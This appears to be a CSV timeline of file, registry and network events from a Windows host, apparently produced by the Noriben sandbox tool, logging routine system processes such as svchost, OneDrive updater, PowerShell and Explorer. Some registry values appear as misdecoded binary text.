+7:08:32,Registry,RegSetValue,Explorer.EXE,4660,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\ActivityDataModel\ReaderRevisionInfo\AEA4F06F-933F-C34B-8C6D-4BC68B48962B,  =  1㌱　笀 †䐢瑡扡獡䥥獮慴据䥥≤㨠㐠ㄹ㤰ਬ†∠敓畱湥散•›㤳ⰰ †愢瑣癩瑩卹潴敲摉•›䄢䅅䘴㘰ⵆ㌹䘳䌭㐳ⵂ䌸䐶㐭䍂㠶㑂㤸㈶≂ਬ†∠楦瑬牥•›੻†††椢剳慥䙤汩整≲㨠〠ਬ†††漢楲楧䙮汩整䭲祥•›ⰰ ††∠瑳瑡䙥汩整䭲祥•›ⰰ ††∠獵牥捁楴湯瑓瑡䙥汩整≲㨠〠 †੽੽
+7:08:32,Registry,RegSetValue,Explorer.EXE,4660,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\ActivityDataModel\ReaderRevisionInfo\AEA4F06F-933F-C34B-8C6D-4BC68B48962B,  =  1㌱　笀 †䐢瑡扡獡䥥獮慴据䥥≤㨠㐠ㄹ㤰ਬ†∠敓畱湥散•›㤳ⰲ †愢瑣癩瑩卹潴敲摉•›䄢䅅䘴㘰ⵆ㌹䘳䌭㐳ⵂ䌸䐶㐭䍂㠶㑂㤸㈶≂ਬ†∠楦瑬牥•›੻†††椢剳慥䙤汩整≲㨠〠ਬ†††漢楲楧䙮汩整䭲祥•›ⰰ ††∠瑳瑡䙥汩整䭲祥•›ⰰ ††∠獵牥捁楴湯瑓瑡䙥汩整≲㨠〠 †੽੽
+7:08:34,File,CreateFile,taskhostw.exe,4244,C:\Users\besto\AppData\Local\Microsoft\Windows\WebCache\V01.chk,f0bf0b054522b889e6a1797945f07a26,,
+7:08:35,File,CreateFolder,powershell.exe,2136,C:\Windows\System32\CatRoot
+7:08:35,File,CreateFolder,powershell.exe,2136,C:\Windows\System32\catroot2
+7:08:35,File,CreateFolder,powershell.exe,2136,C:\Windows\System32\CatRoot
+7:08:35,File,CreateFolder,powershell.exe,2136,C:\Windows\System32\catroot2
+7:08:35,File,CreateFolder,powershell.exe,2136,C:\Windows\System32\CatRoot
+7:08:35,File,CreateFolder,powershell.exe,2136,C:\Windows\System32\catroot2
+7:08:36,Network,TCP Send,powershell.exe,2136,192.168.51.1:80
+7:08:36,Network,TCP Receive,powershell.exe,2136
+7:08:38,File,CreateFile,powershell.exe,2136,C:\Users\besto\AppData\Local\Microsoft\Windows\PowerShell\StartupProfileData-NonInteractive,0b14e8825ed19513043f324c57c8c5c2,,
+7:08:38,Registry,RegSetValue,powershell.exe,2136,HKLM\System\CurrentControlSet\Services\bam\State\UserSettings\S-1-5-21-747391862-3244794023-231862274-1000\\Device\HarddiskVolume1\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,  =  81 BB 11 5D 9F 40 D9 01 00 00 00 00 00 00 00 00
+7:08:38,Registry,RegSetValue,cmd.exe,3144,HKLM\System\CurrentControlSet\Services\bam\State\UserSettings\S-1-5-21-747391862-3244794023-231862274-1000\\Device\HarddiskVolume1\Windows\System32\cmd.exe,  =  20 44 15 5D 9F 40 D9 01 00 00 00 00 00 00 00 00
+7:08:38,Registry,RegSetValue,Conhost.exe,704,HKLM\System\CurrentControlSet\Services\bam\State\UserSettings\S-1-5-21-747391862-3244794023-231862274-1000\\Device\HarddiskVolume1\Windows\System32\conhost.exe,  =  0E 63 16 5D 9F 40 D9 01 00 00 00 00 00 00 00 00
+7:08:38,Registry,RegSetValue,WScript.exe,7440,HKCU\SOFTWARE\Microsoft\Windows Script\Settings\Telemetry\wscript.exe\JScriptSetScriptStateStarted,  =  
+7:08:38,Registry,RegSetValue,WScript.exe,7440,HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Notifications\Data\418A073AA3BC3475,  =  E5 00 00 00 00 00 00 00 04 00 04 00 01 02 08 00
+7:08:45,File,CreateFolder,OneDriveStandaloneUpdater.exe,7596,C:\Users\besto\AppData\LocalLow\Microsoft\CryptnetUrlCache\MetaData
+7:08:45,File,CreateFile,OneDriveStandaloneUpdater.exe,7596,C:\Users\besto\AppData\LocalLow\Microsoft\CryptnetUrlCache\MetaData\57C8EDB95DF3F0AD4EE2DC2B8CFD4157,f4c2bd86de1a819029d4e4cceef1ea37,,
+7:08:45,File,CreateFolder,OneDriveStandaloneUpdater.exe,7596,C:\Users\besto\AppData\LocalLow\Microsoft\CryptnetUrlCache\Content
+7:08:45,File,CreateFile,OneDriveStandaloneUpdater.exe,7596,C:\Users\besto\AppData\LocalLow\Microsoft\CryptnetUrlCache\Content\57C8EDB95DF3F0AD4EE2DC2B8CFD4157,be5eae9bd85769bce02d6e52a4927bcd,,
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\UploadMonthlyInternetBytes,  =  
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\UploadMonthlyLanBytes,  =  
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyInternetBytes,  =  
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyLanBytes,  =  
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyLinkLocalBytes,  =  
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyCdnBytes,  =  
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyCacheHostBytes,  =  
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyGroupBytes,  =  
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyRateFrBps,  =  
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyRateBkBps,  =  
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyRateFrCnt,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyRateBkCnt,  =  1
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\MonthID,  =  2
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DownloadMode_BackCompat,  =  1
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DODownloadMode,  =  1
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DownloadMode_BackCompat,  =  1
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DODownloadMode,  =  1
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\SwarmCount,  =  1
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\CacheSizeBytes,  =  
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\PeerInfoCount,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\CDNConnectionCount,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\LANConnectionCount,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\LinkLocalConnectionCount,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\GroupConnectionCount,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\InternetConnectionCount,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownlinkBps,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownlinkUsageBps,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\UplinkBps,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\UplinkUsageBps,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\FrDownloadRatePct,  =  90
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\BkDownloadRatePct,  =  45
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\UploadRatePct,  =  100
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\MonthlyUploadRestriction,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\UploadCount,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\PriorityDownloadCount,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\PriorityDownloadPendingCount,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\NormalDownloadCount,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\NormalDownloadPendingCount,  =  0
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\CPUpct,  =  0.004881
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\MemoryUsageKB,  =  
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DownloadMode_BackCompat,  =  1
+7:08:49,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DODownloadMode,  =  1
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\UploadMonthlyInternetBytes,  =  
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\UploadMonthlyLanBytes,  =  
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyInternetBytes,  =  
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyLanBytes,  =  
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyLinkLocalBytes,  =  
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyCdnBytes,  =  
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyCacheHostBytes,  =  
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyGroupBytes,  =  
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyRateFrBps,  =  
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyRateBkBps,  =  
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyRateFrCnt,  =  0
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyRateBkCnt,  =  1
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\MonthID,  =  2
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DownloadMode_BackCompat,  =  1
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DODownloadMode,  =  1
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DownloadMode_BackCompat,  =  1
+7:08:50,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DODownloadMode,  =  1
+7:08:55,File,CreateFile,svchost.exe,6788,C:\Users\besto\AppData\Local\Temp\BIT39C7.tmp,N/A
+7:08:55,File,CreateFile,svchost.exe,6788,C:\Users\besto\AppData\Local\Temp\wct39B7.tmp,d41d8cd98f00b204e9800998ecf8427e,,
+7:08:55,Registry,RegSetValue,OneDriveStandaloneUpdater.exe,7596,HKCU\SOFTWARE\Microsoft\OneDrive\Installer\BITS\UpdateDescriptionXml\GUID,  =  E0 86 BC 2A CA 7A 46 49 A3 DC D5 AF 77 6F 18 8C
+7:08:55,Registry,RegSetValue,OneDriveStandaloneUpdater.exe,7596,HKCU\SOFTWARE\Microsoft\OneDrive\Installer\BITS\UpdateDescriptionXml\File,  =  wct39B7.tmp
+7:08:55,Network,TCP Send,svchost.exe,6788,192.168.51.1:443
+7:08:55,Network,TCP Receive,svchost.exe,6788
+7:08:56,File,CreateFile,svchost.exe,2808,C:\Windows\appcompat\Programs\Amcache.hve,N/A
+7:08:56,File,CreateFile,svchost.exe,2808,C:\Windows\appcompat\Programs\Amcache.hve,N/A
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\WritePermissionsCheck,  =  1
+7:08:56,Registry,RegDeleteKey,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\PermissionsCheckTestKey
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\ProgramId,  =  00067a1023673ba9d4ecfa547141d66f9eba00000904
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\FileId,  =  000057794a32e7a327d95c1764de5ee1b54b7201d1df
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\LowerCaseLongPath,  =  c:\users\besto\appdata\local\microsoft\onedrive\onedrivestandaloneupdater.exe
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\LongPathHash,  =  onedrivestandalo|4730483c2b658ef
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\Name,  =  OneDriveStandaloneUpdater.exe
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\OriginalFileName,  =  onedrivestandaloneupdater.exe
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\Publisher,  =  microsoft corporation
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\Version,  =  19.043.0304.0013
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\BinFileVersion,  =  19.43.304.13
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\BinaryType,  =  pe32_i386
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\ProductName,  =  microsoft onedrive
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\ProductVersion,  =  19.043.0304.0013
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\LinkDate,  =  04/23/2019 21:30:53
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\BinProductVersion,  =  19.43.304.13
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\AppxPackageFullName,  =  
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\AppxPackageRelativeId,  =  
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\Size,  =  
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\Language,  =  1033
+7:08:56,Registry,RegSetValue,svchost.exe,2808,\REGISTRY\A\{2c0db136-d325-6766-d691-9dbe0fbc0224}\Root\InventoryApplicationFile\onedrivestandalo|4730483c2b658ef\Usn,  =  
+7:09:00,Registry,RegSetValue,svchost.exe,2844,HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\VFUProvider\StartTime,  =  
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\UploadMonthlyInternetBytes,  =  
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\UploadMonthlyLanBytes,  =  
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyInternetBytes,  =  
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyLanBytes,  =  
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyLinkLocalBytes,  =  
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyCdnBytes,  =  
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyCacheHostBytes,  =  
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyGroupBytes,  =  
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyRateFrBps,  =  
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyRateBkBps,  =  
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyRateFrCnt,  =  0
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyRateBkCnt,  =  1
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\MonthID,  =  2
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DownloadMode_BackCompat,  =  1
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DODownloadMode,  =  1
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DownloadMode_BackCompat,  =  1
+7:09:10,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DODownloadMode,  =  1
+7:09:13,Network,UDP Receive,svchost.exe,2252
+7:09:19,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DownloadMode_BackCompat,  =  1
+7:09:19,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DODownloadMode,  =  1
+7:09:23,Registry,RegSetValue,Explorer.EXE,4660,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\ActivityDataModel\ReaderRevisionInfo\AEA4F06F-933F-C34B-8C6D-4BC68B48962B,  =  1㐱　笀 †䐢瑡扡獡䥥獮慴据䥥≤㨠㐠ㄹ㤰ਬ†∠敓畱湥散•›㤳ⰳ †愢瑣癩瑩卹潴敲摉•›䄢䅅䘴㘰ⵆ㌹䘳䌭㐳ⵂ䌸䐶㐭䍂㠶㑂㤸㈶≂ਬ†∠楦瑬牥•›੻†††椢剳慥䙤汩整≲㨠〠ਬ†††漢楲楧䙮汩整䭲祥•›ⰰ ††∠瑳瑡䙥汩整䭲祥•›ⰰ ††∠獵牥捁楴湯瑓瑡䙥汩整≲㨠〠 †੽੽
+7:09:23,Registry,RegSetValue,Explorer.EXE,4660,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\ActivityDataModel\ReaderRevisionInfo\AEA4F06F-933F-C34B-8C6D-4BC68B48962B,  =  1㐱　笀 †䐢瑡扡獡䥥獮慴据䥥≤㨠㐠ㄹ㤰ਬ†∠敓畱湥散•›㤳ⰵ †愢瑣癩瑩卹潴敲摉•›䄢䅅䘴㘰ⵆ㌹䘳䌭㐳ⵂ䌸䐶㐭䍂㠶㑂㤸㈶≂ਬ†∠楦瑬牥•›੻†††椢剳慥䙤汩整≲㨠〠ਬ†††漢楲楧䙮汩整䭲祥•›ⰰ ††∠瑳瑡䙥汩整䭲祥•›ⰰ ††∠獵牥捁楴湯瑓瑡䙥汩整≲㨠〠 †੽੽
+7:09:24,File,CreateFolder,python.exe,4124,C:\Users\besto\Desktop\Tools\Noriben
+7:09:24,File,CreateFile,DllHost.exe,7404,C:\Users\besto\AppData\Local\Packages\Microsoft.Windows.Search_cw5n1h2txyewy\AppData\Indexed DB\edb.chk,0f84ac1154e94f2f80c1dd68ff1434ed,,
+7:09:24,File,CreateFile,DllHost.exe,7404,C:\Users\besto\AppData\Local\Packages\Microsoft.Windows.Search_cw5n1h2txyewy\AppData\Indexed DB\edb.chk,0f84ac1154e94f2f80c1dd68ff1434ed,,
+7:09:24,File,CreateFile,DllHost.exe,7404,C:\Users\besto\AppData\Local\Packages\Microsoft.Windows.Search_cw5n1h2txyewy\AppData\Indexed DB\edb.chk,0f84ac1154e94f2f80c1dd68ff1434ed,,
+7:09:25,Registry,RegSetValue,ctfmon.exe,4464,HKCU\SOFTWARE\Microsoft\Input\TypingInsights\Insights,  =  02 00 00 00 07 1D E8 C1 31 CC 83 60 A3 D6 D9 C1
+7:09:25,Registry,RegSetValue,svchost.exe,2060,HKLM\SOFTWARE\Microsoft\Multimedia\Audio\Journal\Render,  =  53 00 57 00 44 00 5C 00 4D 00 4D 00 44 00 45 00
+7:09:25,File,CreateFile,svchost.exe,1916,C:\Windows\ServiceProfiles\LocalService\AppData\Local\FontCache,N/A
+7:09:25,File,RenameFile,svchost.exe,1916,C:\Windows\ServiceProfiles\LocalService\AppData\Local\FontCache\FontCache-S-1-5-18.dat,C:\Windows\ServiceProfiles\LocalService\AppData\Local\FontCache\~FontCache-S-1-5-18.dat
+7:09:25,File,CreateFile,svchost.exe,1916,C:\Windows\ServiceProfiles\LocalService\AppData\Local\FontCache,N/A
+7:09:25,File,RenameFile,svchost.exe,1916,C:\Windows\ServiceProfiles\LocalService\AppData\Local\FontCache\FontCache-FontSet-S-1-5-18.dat,C:\Windows\ServiceProfiles\LocalService\AppData\Local\FontCache\~FontCache-FontSet-S-1-5-18.dat
+7:09:25,File,CreateFile,svchost.exe,1916,C:\Windows\ServiceProfiles\LocalService\AppData\Local\FontCache\~FontCache-S-1-5-18.dat,N/A
